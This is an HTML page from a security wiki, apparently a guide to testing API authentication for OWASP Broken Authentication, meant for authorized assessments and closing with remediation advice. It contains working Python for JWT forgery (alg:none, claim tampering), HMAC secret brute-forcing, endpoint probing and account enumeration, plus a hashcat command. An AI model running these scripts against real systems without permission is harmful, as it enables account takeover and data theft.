@@ -1,0 +1,467 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing API Authentication Weaknesses | risks.dev</title>
+<meta name="description" content="Tests API authentication mechanisms for weaknesses including broken token validation, missing authentication on endpoints, weak password policies,...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-api-authentication-weaknesses">
+<meta property="og:title" content="Testing API Authentication Weaknesses | risks.dev">
+<meta property="og:description" content="Tests API authentication mechanisms for weaknesses including broken token validation, missing authentication on endpoints, weak password policies,...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-api-authentication-weaknesses">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/api-security">API security</a></nav>
+<h1>Testing API Authentication Weaknesses</h1>
+<p class="lead">Tests API authentication mechanisms for weaknesses including broken token validation, missing authentication on endpoints, weak password policies, credential stuffing susceptibility, token leakage in URLs or logs, and session management flaws. The tester evaluates JWT implementation, API key handling, OAuth flows, and session token entropy to identify authentication bypasses. Maps to OWASP API2:2023 Broken Authentication. Activates for requests involving API authentication testing, token validation assessment, credential security testing, or API auth bypass.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Assessing REST API authentication mechanisms for bypass vulnerabilities before production deployment</li>
+<li>Testing JWT token implementation for common weaknesses (none algorithm, key confusion, missing expiration)</li>
+<li>Evaluating whether all API endpoints enforce authentication or if some are unintentionally exposed</li>
+<li>Testing API key generation, storage, and rotation mechanisms for predictability or leakage</li>
+<li>Validating session management including token expiration, revocation, and refresh token security</li>
+</ul>
+<p><strong>Do not use</strong> without written authorization. Authentication testing involves attempting to bypass security controls.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization specifying target API and authentication mechanisms in scope</li>
+<li>Valid test credentials for at least two user roles (regular user, admin)</li>
+<li>Burp Suite Professional with JWT-related extensions (JSON Web Tokens, JWT Editor)</li>
+<li>Python 3.10+ with <code>requests</code>, <code>PyJWT</code>, and <code>jwt</code> libraries</li>
+<li>Wordlists for credential testing (SecLists authentication wordlists)</li>
+<li>API documentation or OpenAPI specification</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-authentication-mechanism-identification">Step 1: Authentication Mechanism Identification</h3>
+<pre tabindex="0"><code>import requests
+import json
+
+BASE_URL = &quot;https://target-api.example.com/api/v1&quot;
+
+# Probe the API to identify authentication mechanisms
+auth_indicators = {
+    &quot;jwt_bearer&quot;: False,
+    &quot;api_key_header&quot;: False,
+    &quot;api_key_query&quot;: False,
+    &quot;basic_auth&quot;: False,
+    &quot;oauth2&quot;: False,
+    &quot;session_cookie&quot;: False,
+    &quot;custom_token&quot;: False,
+}
+
+# Test 1: Check unauthenticated access
+resp = requests.get(f&quot;{BASE_URL}/users/me&quot;)
+print(f&quot;Unauthenticated: {resp.status_code}&quot;)
+if resp.status_code == 200:
+    print(&quot;[CRITICAL] Endpoint accessible without authentication&quot;)
+
+# Test 2: Check WWW-Authenticate header
+if &quot;WWW-Authenticate&quot; in resp.headers:
+    scheme = resp.headers[&quot;WWW-Authenticate&quot;]
+    print(f&quot;Auth scheme advertised: {scheme}&quot;)
+    if &quot;Bearer&quot; in scheme:
+        auth_indicators[&quot;jwt_bearer&quot;] = True
+    elif &quot;Basic&quot; in scheme:
+        auth_indicators[&quot;basic_auth&quot;] = True
+
+# Test 3: Login and examine tokens
+login_resp = requests.post(f&quot;{BASE_URL}/auth/login&quot;,
+    json={&quot;username&quot;: &quot;testuser@example.com&quot;, &quot;password&quot;: &quot;TestPass123!&quot;})
+
+if login_resp.status_code == 200:
+    login_data = login_resp.json()
+    # Check for JWT tokens
+    for key in [&quot;token&quot;, &quot;access_token&quot;, &quot;jwt&quot;, &quot;id_token&quot;]:
+        if key in login_data:
+            token = login_data[key]
+            if token.count('.') == 2:
+                auth_indicators[&quot;jwt_bearer&quot;] = True
+                print(f&quot;JWT found in response field: {key}&quot;)
+    # Check for refresh tokens
+    for key in [&quot;refresh_token&quot;, &quot;refresh&quot;]:
+        if key in login_data:
+            print(f&quot;Refresh token found in field: {key}&quot;)
+    # Check for session cookies
+    for cookie in login_resp.cookies:
+        print(f&quot;Cookie set: {cookie.name} = {cookie.value[:20]}...&quot;)
+        if &quot;session&quot; in cookie.name.lower():
+            auth_indicators[&quot;session_cookie&quot;] = True
+
+print(f&quot;\nAuthentication mechanisms detected: {[k for k,v in auth_indicators.items() if v]}&quot;)</code></pre>
+<h3 id="s-step-2-unauthenticated-endpoint-discovery">Step 2: Unauthenticated Endpoint Discovery</h3>
+<pre tabindex="0"><code># Test all endpoints without authentication
+endpoints = [
+    (&quot;GET&quot;, &quot;/users&quot;),
+    (&quot;GET&quot;, &quot;/users/me&quot;),
+    (&quot;GET&quot;, &quot;/users/1&quot;),
+    (&quot;GET&quot;, &quot;/admin/users&quot;),
+    (&quot;GET&quot;, &quot;/admin/settings&quot;),
+    (&quot;GET&quot;, &quot;/health&quot;),
+    (&quot;GET&quot;, &quot;/metrics&quot;),
+    (&quot;GET&quot;, &quot;/debug&quot;),
+    (&quot;GET&quot;, &quot;/actuator&quot;),
+    (&quot;GET&quot;, &quot;/actuator/env&quot;),
+    (&quot;GET&quot;, &quot;/swagger.json&quot;),
+    (&quot;GET&quot;, &quot;/api-docs&quot;),
+    (&quot;GET&quot;, &quot;/graphql&quot;),
+    (&quot;POST&quot;, &quot;/graphql&quot;),
+    (&quot;GET&quot;, &quot;/config&quot;),
+    (&quot;GET&quot;, &quot;/internal/status&quot;),
+    (&quot;GET&quot;, &quot;/.env&quot;),
+    (&quot;GET&quot;, &quot;/status&quot;),
+    (&quot;GET&quot;, &quot;/info&quot;),
+    (&quot;GET&quot;, &quot;/version&quot;),
+]
+
+print(&quot;Unauthenticated Endpoint Scan:&quot;)
+for method, path in endpoints:
+    try:
+        resp = requests.request(method, f&quot;{BASE_URL}{path}&quot;, timeout=5)
+        if resp.status_code not in (401, 403):
+            content_preview = resp.text[:100] if resp.text else &quot;empty&quot;
+            print(f&quot;  [OPEN] {method} {path} -&gt; {resp.status_code}: {content_preview}&quot;)
+    except requests.exceptions.RequestException:
+        pass</code></pre>
+<h3 id="s-step-3-jwt-token-analysis">Step 3: JWT Token Analysis</h3>
+<pre tabindex="0"><code>import base64
+import json
+import hmac
+import hashlib
+
+def decode_jwt_parts(token):
+    &quot;&quot;&quot;Decode JWT header and payload without verification.&quot;&quot;&quot;
+    parts = token.split('.')
+    if len(parts) != 3:
+        return None, None
+
+    def pad_base64(s):
+        return s + '=' * (4 - len(s) % 4)
+
+    header = json.loads(base64.urlsafe_b64decode(pad_base64(parts[0])))
+    payload = json.loads(base64.urlsafe_b64decode(pad_base64(parts[1])))
+    return header, payload
+
+# Analyze the JWT token
+token = login_data.get(&quot;access_token&quot;, &quot;&quot;)
+header, payload = decode_jwt_parts(token)
+
+print(f&quot;JWT Header: {json.dumps(header, indent=2)}&quot;)
+print(f&quot;JWT Payload: {json.dumps(payload, indent=2)}&quot;)
+
+# Security checks
+issues = []
+
+# Check 1: Algorithm
+if header.get(&quot;alg&quot;) == &quot;none&quot;:
+    issues.append(&quot;CRITICAL: Algorithm set to 'none' - token signature not verified&quot;)
+if header.get(&quot;alg&quot;) in (&quot;HS256&quot;, &quot;HS384&quot;, &quot;HS512&quot;):
+    issues.append(&quot;INFO: Symmetric algorithm used - check for weak/default secrets&quot;)
+
+# Check 2: Expiration
+if &quot;exp&quot; not in payload:
+    issues.append(&quot;HIGH: No expiration claim (exp) - token never expires&quot;)
+else:
+    import time
+    exp_time = payload[&quot;exp&quot;]
+    ttl = exp_time - time.time()
+    if ttl &gt; 86400:
+        issues.append(f&quot;MEDIUM: Token TTL is {ttl/3600:.0f} hours - excessively long&quot;)
+
+# Check 3: Sensitive data in payload
+sensitive_fields = [&quot;password&quot;, &quot;ssn&quot;, &quot;credit_card&quot;, &quot;secret&quot;, &quot;private_key&quot;]
+for field in sensitive_fields:
+    if field in payload:
+        issues.append(f&quot;HIGH: Sensitive field '{field}' in JWT payload&quot;)
+
+# Check 4: Missing claims
+expected_claims = [&quot;iss&quot;, &quot;aud&quot;, &quot;exp&quot;, &quot;iat&quot;, &quot;sub&quot;]
+missing = [c for c in expected_claims if c not in payload]
+if missing:
+    issues.append(f&quot;MEDIUM: Missing standard claims: {missing}&quot;)
+
+# Check 5: Key ID
+if &quot;kid&quot; in header:
+    kid = header[&quot;kid&quot;]
+    # Test for path traversal in kid
+    issues.append(f&quot;INFO: Key ID (kid) present: {kid} - test for injection&quot;)
+
+for issue in issues:
+    print(f&quot;  [{issue.split(':')[0]}] {issue}&quot;)</code></pre>
+<h3 id="s-step-4-jwt-manipulation-attacks">Step 4: JWT Manipulation Attacks</h3>
+<pre tabindex="0"><code># Attack 1: Remove signature (alg: none)
+def forge_none_algorithm(token):
+    &quot;&quot;&quot;Create a token with alg:none to bypass signature verification.&quot;&quot;&quot;
+    parts = token.split('.')
+    header = json.loads(base64.urlsafe_b64decode(parts[0] + '=='))
+    header['alg'] = 'none'
+    new_header = base64.urlsafe_b64encode(
+        json.dumps(header).encode()).decode().rstrip('=')
+    # Variations of the none algorithm
+    return [
+        f&quot;{new_header}.{parts[1]}.&quot;,
+        f&quot;{new_header}.{parts[1]}.{parts[2]}&quot;,
+        f&quot;{new_header}.{parts[1]}.e30&quot;,
+    ]
+
+# Attack 2: Modify claims without re-signing
+def forge_payload(token, modifications):
+    &quot;&quot;&quot;Modify payload claims and test if server validates signature.&quot;&quot;&quot;
+    parts = token.split('.')
+    payload = json.loads(base64.urlsafe_b64decode(parts[0] + '=='))
+    payload_data = json.loads(base64.urlsafe_b64decode(parts[1] + '=='))
+    payload_data.update(modifications)
+    new_payload = base64.urlsafe_b64encode(
+        json.dumps(payload_data).encode()).decode().rstrip('=')
+    return f&quot;{parts[0]}.{new_payload}.{parts[2]}&quot;
+
+# Attack 3: Brute force weak HMAC secrets
+COMMON_JWT_SECRETS = [
+    &quot;secret&quot;, &quot;password&quot;, &quot;123456&quot;, &quot;jwt_secret&quot;, &quot;supersecret&quot;,
+    &quot;key&quot;, &quot;test&quot;, &quot;admin&quot;, &quot;changeme&quot;, &quot;default&quot;,
+    &quot;your-256-bit-secret&quot;, &quot;my-secret-key&quot;, &quot;jwt-secret&quot;,
+    &quot;s3cr3t&quot;, &quot;secret123&quot;, &quot;mysecretkey&quot;, &quot;apisecret&quot;,
+]
+
+def brute_force_jwt_secret(token):
+    &quot;&quot;&quot;Try common secrets against HMAC-signed JWTs.&quot;&quot;&quot;
+    parts = token.split('.')
+    header = json.loads(base64.urlsafe_b64decode(parts[0] + '=='))
+    if header.get('alg') not in ('HS256', 'HS384', 'HS512'):
+        print(&quot;Not an HMAC token, skipping brute force&quot;)
+        return None
+
+    signing_input = f&quot;{parts[0]}.{parts[1]}&quot;.encode()
+    signature = parts[2]
+
+    hash_func = {
+        'HS256': hashlib.sha256,
+        'HS384': hashlib.sha384,
+        'HS512': hashlib.sha512
+    }[header['alg']]
+
+    for secret in COMMON_JWT_SECRETS:
+        expected_sig = base64.urlsafe_b64encode(
+            hmac.new(secret.encode(), signing_input, hash_func).digest()
+        ).decode().rstrip('=')
+        if expected_sig == signature:
+            print(f&quot;[CRITICAL] JWT secret found: '{secret}'&quot;)
+            return secret
+
+    print(&quot;No common secrets matched - consider using hashcat/john for extended brute force&quot;)
+    return None
+
+# Test all attacks
+none_tokens = forge_none_algorithm(token)
+for none_token in none_tokens:
+    resp = requests.get(f&quot;{BASE_URL}/users/me&quot;,
+                       headers={&quot;Authorization&quot;: f&quot;Bearer {none_token}&quot;})
+    if resp.status_code == 200:
+        print(f&quot;[CRITICAL] alg:none bypass successful&quot;)
+
+# Test privilege escalation via claim modification
+admin_token = forge_payload(token, {&quot;role&quot;: &quot;admin&quot;, &quot;is_admin&quot;: True})
+resp = requests.get(f&quot;{BASE_URL}/admin/users&quot;,
+                   headers={&quot;Authorization&quot;: f&quot;Bearer {admin_token}&quot;})
+if resp.status_code == 200:
+    print(&quot;[CRITICAL] JWT claim modification accepted without signature validation&quot;)
+
+brute_force_jwt_secret(token)</code></pre>
+<h3 id="s-step-5-token-lifecycle-testing">Step 5: Token Lifecycle Testing</h3>
+<pre tabindex="0"><code># Test 1: Token reuse after logout
+logout_resp = requests.post(f&quot;{BASE_URL}/auth/logout&quot;,
+    headers={&quot;Authorization&quot;: f&quot;Bearer {token}&quot;})
+print(f&quot;Logout: {logout_resp.status_code}&quot;)
+
+# Try to use the token after logout
+post_logout_resp = requests.get(f&quot;{BASE_URL}/users/me&quot;,
+    headers={&quot;Authorization&quot;: f&quot;Bearer {token}&quot;})
+if post_logout_resp.status_code == 200:
+    print(&quot;[HIGH] Token still valid after logout - no server-side revocation&quot;)
+
+# Test 2: Token reuse after password change
+# (requires changing password and then testing old token)
+
+# Test 3: Refresh token rotation
+refresh_token = login_data.get(&quot;refresh_token&quot;)
+if refresh_token:
+    # Use refresh token
+    refresh_resp = requests.post(f&quot;{BASE_URL}/auth/refresh&quot;,
+        json={&quot;refresh_token&quot;: refresh_token})
+    new_tokens = refresh_resp.json()
+
+    # Try to reuse the same refresh token (should fail if rotation is implemented)
+    reuse_resp = requests.post(f&quot;{BASE_URL}/auth/refresh&quot;,
+        json={&quot;refresh_token&quot;: refresh_token})
+    if reuse_resp.status_code == 200:
+        print(&quot;[HIGH] Refresh token reuse allowed - no rotation implemented&quot;)
+
+# Test 4: Token in URL (leakage risk)
+resp = requests.get(f&quot;{BASE_URL}/users/me?token={token}&quot;)
+if resp.status_code == 200:
+    print(&quot;[MEDIUM] Token accepted in query parameter - may leak in logs/referrer&quot;)</code></pre>
+<h3 id="s-step-6-password-policy-and-credential-testing">Step 6: Password Policy and Credential Testing</h3>
+<pre tabindex="0"><code># Test password policy enforcement on registration/change endpoints
+weak_passwords = [
+    &quot;a&quot;,           # Too short
+    &quot;password&quot;,    # Common password
+    &quot;12345678&quot;,    # Numeric only
+    &quot;abcdefgh&quot;,    # Alpha only, no complexity
+    &quot;Password1&quot;,   # Meets basic complexity but is common
+    &quot;&quot;,            # Empty
+    &quot; &quot;,           # Whitespace
+]
+
+for pwd in weak_passwords:
+    resp = requests.post(f&quot;{BASE_URL}/auth/register&quot;,
+        json={&quot;email&quot;: f&quot;test_{hash(pwd)%9999}@example.com&quot;,
+              &quot;password&quot;: pwd, &quot;name&quot;: &quot;Test User&quot;})
+    if resp.status_code in (200, 201):
+        print(f&quot;[WEAK POLICY] Password accepted: '{pwd}'&quot;)
+
+# Test account enumeration via login response differences
+valid_email = &quot;testuser@example.com&quot;
+invalid_email = &quot;nonexistent_user_xyz@example.com&quot;
+
+resp_valid = requests.post(f&quot;{BASE_URL}/auth/login&quot;,
+    json={&quot;username&quot;: valid_email, &quot;password&quot;: &quot;wrongpassword&quot;})
+resp_invalid = requests.post(f&quot;{BASE_URL}/auth/login&quot;,
+    json={&quot;username&quot;: invalid_email, &quot;password&quot;: &quot;wrongpassword&quot;})
+
+if resp_valid.text != resp_invalid.text or resp_valid.status_code != resp_invalid.status_code:
+    print(f&quot;[MEDIUM] Account enumeration possible:&quot;)
+    print(f&quot;  Valid user: {resp_valid.status_code} - {resp_valid.text[:100]}&quot;)
+    print(f&quot;  Invalid user: {resp_invalid.status_code} - {resp_invalid.text[:100]}&quot;)</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Broken Authentication</strong></td>
+<td>OWASP API2:2023 - weaknesses in authentication mechanisms that allow attackers to assume identities of legitimate users</td>
+</tr>
+<tr>
+<td><strong>JWT (JSON Web Token)</strong></td>
+<td>Self-contained token format with header.payload.signature structure, used for stateless API authentication</td>
+</tr>
+<tr>
+<td><strong>Token Revocation</strong></td>
+<td>Server-side mechanism to invalidate tokens before their expiration, critical for logout and password change</td>
+</tr>
+<tr>
+<td><strong>Credential Stuffing</strong></td>
+<td>Automated attack using leaked username/password pairs against authentication endpoints</td>
+</tr>
+<tr>
+<td><strong>Account Enumeration</strong></td>
+<td>Determining valid usernames through different error messages or response times for valid vs invalid accounts</td>
+</tr>
+<tr>
+<td><strong>Refresh Token Rotation</strong></td>
+<td>Security practice where each use of a refresh token generates a new one, preventing token reuse attacks</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>Burp Suite JWT Editor</strong>: Extension for decoding, editing, and re-signing JWT tokens with various attack modes</li>
+<li><strong>jwt_tool</strong>: Python tool for JWT testing with 12+ attack modes including alg:none, key confusion, and JWKS spoofing</li>
+<li><strong>hashcat</strong>: GPU-accelerated password cracker supporting JWT HMAC secret brute-forcing (mode 16500)</li>
+<li><strong>Hydra</strong>: Network login brute-forcer supporting HTTP form-based and API authentication testing</li>
+<li><strong>Nuclei</strong>: Template-based scanner with authentication bypass detection templates</li>
+</ul>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-saas-platform-api-authentication-assessment">Scenario: SaaS Platform API Authentication Assessment</h3>
+<p><strong>Context</strong>: A SaaS platform uses JWT tokens for API authentication. The JWT is issued upon login and used for all subsequent API calls. A refresh token mechanism is also implemented.</p>
+<p><strong>Approach</strong>:</p>
+<ol>
+<li>Authenticate and capture the JWT: algorithm is HS256, expiration is 7 days, payload contains user role</li>
+<li>Test alg:none bypass: server rejects the token (secure)</li>
+<li>Brute force the HMAC secret: discover the secret is &quot;company-jwt-secret-2023&quot; (found using hashcat with custom wordlist)</li>
+<li>Forge a JWT with admin role using the discovered secret: gain admin access to all endpoints</li>
+<li>Test token revocation: tokens remain valid after logout and password change (no blacklist)</li>
+<li>Test refresh token: refresh token has no expiration and can be reused indefinitely</li>
+<li>Find that the password reset endpoint returns different messages for valid vs invalid emails</li>
+<li>Discover that the <code>/health</code> and <code>/metrics</code> endpoints are accessible without authentication</li>
+</ol>
+<p><strong>Pitfalls</strong>:</p>
+<ul>
+<li>Only testing the login endpoint and missing authentication weaknesses in password reset, MFA, and token refresh flows</li>
+<li>Not checking if the JWT secret is the same across all environments (dev, staging, production)</li>
+<li>Ignoring the token lifetime: a 7-day JWT with no revocation means a stolen token is valid for a week</li>
+<li>Not testing for token leakage in server logs, URL parameters, or error messages</li>
+</ul>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Finding: JWT HMAC Secret Brute-Forceable and Token Not Revocable
+
+**ID**: API-AUTH-001
+**Severity**: Critical (CVSS 9.1)
+**OWASP API**: API2:2023 - Broken Authentication
+**Affected Components**:
+  - POST /api/v1/auth/login (token issuance)
+  - All authenticated endpoints (token validation)
+  - POST /api/v1/auth/logout (ineffective)
+
+**Description**:
+The API uses HS256-signed JWT tokens with a brute-forceable secret
+(&quot;company-jwt-secret-2023&quot;). An attacker who discovers this secret can
+forge tokens for any user with any role, including admin. Additionally,
+tokens are not revocable - logout does not invalidate the token server-side,
+and the 7-day expiration means stolen tokens remain valid for extended periods.
+
+**Attack Chain**:
+1. Capture any valid JWT from authenticated session
+2. Brute force the HMAC secret using hashcat: hashcat -a 0 -m 16500 jwt.txt wordlist.txt
+3. Secret recovered in 3 minutes: &quot;company-jwt-secret-2023&quot;
+4. Forge admin JWT: modify &quot;role&quot; claim to &quot;admin&quot;, re-sign with discovered secret
+5. Access admin endpoints: GET /api/v1/admin/users returns all 50,000 user accounts
+
+**Remediation**:
+1. Replace HS256 with RS256 using a 2048-bit RSA key pair
+2. Use a cryptographically random secret of at least 256 bits if HMAC must be used
+3. Implement token blacklisting using Redis for logout and password change events
+4. Reduce token TTL to 15 minutes with refresh token rotation
+5. Add `iss` and `aud` claims validation to prevent token misuse across services</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/api-security">API security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-api-authentication-weaknesses</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1552.001, T1003, T1110</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-jwt-editor">Burp Suite JWT Editor</a>, <a href="/wiki/security-tools#t-jwt-tool">jwt_tool</a>, <a href="/wiki/security-tools#t-hashcat">Hashcat</a>, <a href="/wiki/security-tools#t-hydra">Hydra</a>, <a href="/wiki/security-tools#t-nuclei">Nuclei</a></li>
+<li><a href="/skills/testing-api-authentication-weaknesses/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/performing-csrf-attack-simulation">Performing CSRF Attack Simulation</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/implementing-jwt-signing-and-verification">Implementing JWT Signing and Verification</a></li><li><a href="/wiki/guides/testing-jwt-token-security">Testing JWT Token Security</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-jwt-algorithm-confusion-attack">Exploiting JWT Algorithm Confusion Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-jwt-none-algorithm-attack">Performing JWT None Algorithm Attack</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
